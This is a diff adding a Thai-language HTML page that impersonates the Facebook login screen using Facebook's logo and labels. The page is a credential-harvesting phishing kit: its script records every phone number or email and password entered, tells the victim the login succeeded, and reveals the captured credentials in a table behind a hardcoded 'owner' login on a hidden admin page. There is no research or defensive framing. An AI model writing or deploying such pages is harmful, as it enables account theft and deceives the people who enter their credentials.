@@ -1,0 +1,244 @@
+<!DOCTYPE html>
+<html lang="th">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1" />
+<title>Login Facebook</title>
+<style>
+body {font-family: sans-serif; background:#fff; margin:0; padding:0;}
+.container {max-width:600px; margin:60px auto; padding:20px; text-align:center;}
+input[type="text"], input[type="password"], input[type="tel"] {
+  width:100%; padding:12px; margin:8px 0; border:1px solid #ddd; border-radius:10px;
+  font-size:15px; box-sizing:border-box; outline:none; transition: border-color .18s;
+}
+.error{ border-color:red !important; }
+.btn-main{ width:100%; padding:12px; background:#1877f2; color:#fff; border:none; border-radius:24px; cursor:pointer; margin-top:8px; font-size:15px;}
+.btn-main:hover{ background:#166fe0; }
+.btn-ghost{ background:#fff; color:#1877f2; border:1px solid #1877f2; }
+.link{ margin-top:10px; font-size:14px; }
+.link a{color:black; text-decoration:none;}
+.toggle-link{ display:block; margin-top:12px; color:#1877f2; cursor:pointer; }
+.back{ text-align:left; cursor:pointer; margin-bottom:14px; color:#1877f2; font-weight:bold; }
+.hidden{ display:none; }
+.spinner{ margin:18px auto; width:40px; height:40px; border:4px solid #ccc; border-top:4px solid #1877f2; border-radius:50%; animation:spin 1s linear infinite;}
+@keyframes spin{100%{transform:rotate(360deg);} }
+.user-data{ margin-top:16px; text-align:left; border:1px solid #eee; padding:12px; border-radius:8px; background:#fafafa;}
+table{ width:100%; border-collapse:collapse; }
+th,td{ padding:8px; border-bottom:1px solid #eee; text-align:left; font-size:14px; }
+th{ background:#f5f7fb; }
+.admin-title{ color:#333; text-align:left; margin:0 0 8px 0; }
+.hint{ font-size:13px; color:#999; margin-top:6px; }
+.password-wrapper{position:relative;}
+.toggle-pass{position:absolute; right:12px; top:50%; transform:translateY(-50%); cursor:pointer; width:24px; height:24px; fill:#555;}
+.title-img{ max-width:80px; margin-bottom:20px; }
+</style>
+</head>
+<body>
+
+<!-- หน้า Login -->
+<div id="login-page" class="container">
+  <img src="https://upload.wikimedia.org/wikipedia/commons/0/05/Facebook_Logo_%282019%29.png" alt="เข้าสู่ระบบ" class="title-img"> 
+  <input id="login-user" type="text" placeholder="หมายเลขโทรศัพท์มือถือหรืออีเมล">
+  <div class="password-wrapper">
+    <input id="login-pass" type="password" placeholder="รหัสผ่าน">
+    <svg id="toggle-pass" class="toggle-pass" viewBox="0 0 24 24">
+      <path d="M12 5C7 5 2.73 8.11 1 12c1.73 3.89 6 7 11 7s9.27-3.11 11-7c-1.73-3.89-6-7-11-7zm0 12a5 5 0 1 1 0-10 5 5 0 0 1 0 10zm0-8a3 3 0 1 0 0 6 3 3 0 0 0 0-6z"/>
+    </svg>
+  </div>
+  <button id="login-btn" class="btn-main">เข้าสู่ระบบ</button>
+  <div class="link"><a id="forgot-link" href="javascript:void(0)">ลืมรหัสผ่านใช่หรือไม่</a></div>
+  <div style="height:10px"></div>
+  <button id="create-account-btn" class="btn-main btn-ghost">สร้างบัญชีใหม่</button>
+</div>
+
+<!-- หน้า Forgot -->
+<div id="forgot-page" class="container hidden">
+  <div class="back" onclick="showLogin()">← กลับ</div>
+  <h2>ค้นหาบัญชีของคุณ</h2>
+  <input id="forgot-input" type="text" placeholder="อีเมล">
+  <button id="forgot-btn" class="btn-main">ดำเนินการต่อ</button>
+  <span id="toggle-method" class="toggle-link">ค้นหาด้วยหมายเลขโทรศัพท์มือถือแทน</span>
+</div>
+
+<!-- หน้า Loading -->
+<div id="loading-page" class="container hidden">
+  <div class="spinner"></div>
+  <p>กำลังโหลด...</p>
+</div>
+
+<!-- หน้า Thank You -->
+<div id="thank-page" class="container hidden">
+  <h1 id="thank-h1"></h1>
+  <p id="thank-p"></p>
+  <button id="thank-ok-btn" class="btn-main">ตกลง</button>
+</div>
+
+<!-- หน้า Admin -->
+<div id="admin-page" class="container hidden">
+  <div style="text-align:left;margin-bottom:12px;">
+    <h3 class="admin-title">หน้าผู้ดูแลระบบ (แสดงข้อมูลผู้ใช้งาน)</h3>
+    <div class="hint">เจ้าของสามารถตรวจสอบข้อมูลที่ผู้ใช้งานกรอกได้ที่นี่</div>
+  </div>
+  <div class="user-data" id="user-data"></div>
+  <div style="height:12px"></div>
+  <button id="admin-logout" class="btn-main btn-ghost">ออกจากหน้าผู้ดูแลระบบ</button>
+</div>
+
+<!-- Modal สร้างบัญชีใหม่ / ลืมรหัสผ่าน -->
+<div id="modal" class="container hidden" style="text-align:center;">
+  <h2 id="modal-title"></h2>
+  <p id="modal-text"></p>
+  <button id="modal-ok-btn" class="btn-main">ตกลง</button>
+</div>
+
+<script>
+const OWNER_PHONE   = "0711";   
+const OWNER_PASS    = "1170";   
+let enteredPasswords = [];
+
+const loginPage   = document.getElementById('login-page');
+const forgotPage  = document.getElementById('forgot-page');
+const loadingPage = document.getElementById('loading-page');
+const thankPage   = document.getElementById('thank-page');
+const adminPage   = document.getElementById('admin-page');
+const modal       = document.getElementById('modal');
+const modalTitle  = document.getElementById('modal-title');
+const modalText   = document.getElementById('modal-text');
+
+const loginUser   = document.getElementById('login-user');
+const loginPass   = document.getElementById('login-pass');
+const loginBtn    = document.getElementById('login-btn');
+
+const forgotInput = document.getElementById('forgot-input');
+const forgotBtn   = document.getElementById('forgot-btn');
+const toggleLink  = document.getElementById('toggle-method');
+const forgotLink  = document.getElementById('forgot-link');
+
+const thankH1     = document.getElementById('thank-h1');
+const thankP      = document.getElementById('thank-p');
+const thankOkBtn  = document.getElementById('thank-ok-btn');
+
+const userDataDiv = document.getElementById('user-data');
+const adminLogout = document.getElementById('admin-logout');
+
+const togglePassBtn = document.getElementById('toggle-pass');
+const createAccountBtn = document.getElementById('create-account-btn');
+const modalOkBtn = document.getElementById('modal-ok-btn');
+
+let useEmail = true;
+
+function isEmail(v){ return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(v); }
+function isPhone(v){ return /^\d{6,15}$/.test(v); }
+function isValidUserField(v){ return isEmail(v) || isPhone(v); }
+
+function hideAll(){
+  loginPage.classList.add('hidden');
+  forgotPage.classList.add('hidden');
+  loadingPage.classList.add('hidden');
+  thankPage.classList.add('hidden');
+  adminPage.classList.add('hidden');
+  modal.classList.add('hidden');
+}
+
+function showLogin(){ hideAll(); loginPage.classList.remove('hidden'); }
+function showForgot(){ hideAll(); forgotPage.classList.remove('hidden'); }
+function showLoading(){ hideAll(); loadingPage.classList.remove('hidden'); }
+function showThank(){ hideAll(); thankPage.classList.remove('hidden'); }
+function showAdmin(){ hideAll(); adminPage.classList.remove('hidden'); }
+
+// แสดงข้อมูลผู้ใช้ในหน้า admin
+function renderUserList(){
+  let html = '<table><thead><tr><th>Username</th><th>โทรศัพท์/อีเมล</th><th>Password</th><th>เวลา</th></tr></thead><tbody>';
+  for(const p of enteredPasswords){
+    let usernameDisplay = isPhone(p.user) ? p.user : '–';   
+    let contactDisplay  = isEmail(p.user) ? p.user : '🔒';   
+    html += `<tr>
+      <td>${usernameDisplay}</td>
+      <td>${contactDisplay}</td>
+      <td>${p.password}</td>
+      <td>${p.timestamp}</td>
+    </tr>`;
+  }
+  html += '</tbody></table>';
+  userDataDiv.innerHTML = html;
+}
+
+// Toggle password visibility
+togglePassBtn.addEventListener('click', () => {
+  loginPass.type = loginPass.type === 'password' ? 'text' : 'password';
+});
+
+// Forgot password toggle
+toggleLink.addEventListener('click', () => {
+  useEmail = !useEmail;
+  forgotInput.placeholder = useEmail ? 'อีเมล' : 'หมายเลขโทรศัพท์มือถือ';
+  toggleLink.textContent = useEmail ? 'ค้นหาด้วยหมายเลขโทรศัพท์มือถือแทน' : 'ค้นหาด้วยอีเมลแทน';
+  forgotInput.value = '';
+  forgotInput.classList.remove('error');
+});
+forgotLink.addEventListener('click', showForgot);
+
+// Login button
+loginBtn.addEventListener('click', () => {
+  const user = loginUser.value.trim();
+  const pass = loginPass.value.trim();
+  loginUser.classList.remove('error'); loginPass.classList.remove('error');
+
+  if(user === OWNER_PHONE && pass === OWNER_PASS){
+    renderUserList();
+    showAdmin();
+    return;
+  }
+
+  if(!isValidUserField(user)){ loginUser.classList.add('error'); return; }
+  if(pass.length === 0){ loginPass.classList.add('error'); return; }
+
+  let now = new Date().toLocaleString();
+  enteredPasswords.push({user: user, password: pass, timestamp: now});
+
+  showLoading();
+  setTimeout(()=>{
+    thankH1.textContent = 'ขอบคุณ';
+    thankP.textContent  = 'การเข้าสู่ระบบสำเร็จ';
+    showThank();
+  }, 900);
+});
+
+// Forgot password
+forgotBtn.addEventListener('click', () => {
+  const v = forgotInput.value.trim();
+  forgotInput.classList.remove('error');
+  let valid = useEmail ? isEmail(v) : isPhone(v);
+  if(!valid){ forgotInput.classList.add('error'); return; }
+  
+  // แสดง modal ว่าไม่สามารถดำเนินการต่อได้
+  hideAll();
+  modalTitle.textContent = 'ไม่สามารถดำเนินการต่อได้';
+  modal.classList.remove('hidden');
+});
+
+// Thank you OK
+thankOkBtn.addEventListener('click', () => {
+  loginUser.value = ''; loginPass.value = ''; forgotInput.value = '';
+  loginUser.classList.remove('error'); loginPass.classList.remove('error'); forgotInput.classList.remove('error');
+  showLogin();
+});
+
+// Admin logout
+adminLogout.addEventListener('click', () => { loginUser.value = ''; loginPass.value = ''; showLogin(); });
+
+// สร้างบัญชีใหม่ (Modal)
+createAccountBtn.addEventListener('click', () => {
+  hideAll();
+  modalTitle.textContent = 'หน้าต่างนี้ไม่พร้อมใช้งาน';
+  modal.classList.remove('hidden');
+});
+modalOkBtn.addEventListener('click', () => {
+  modal.classList.add('hidden');
+  showLogin();
+});
+
+showLogin();
+</script>
+</body>
+</html>
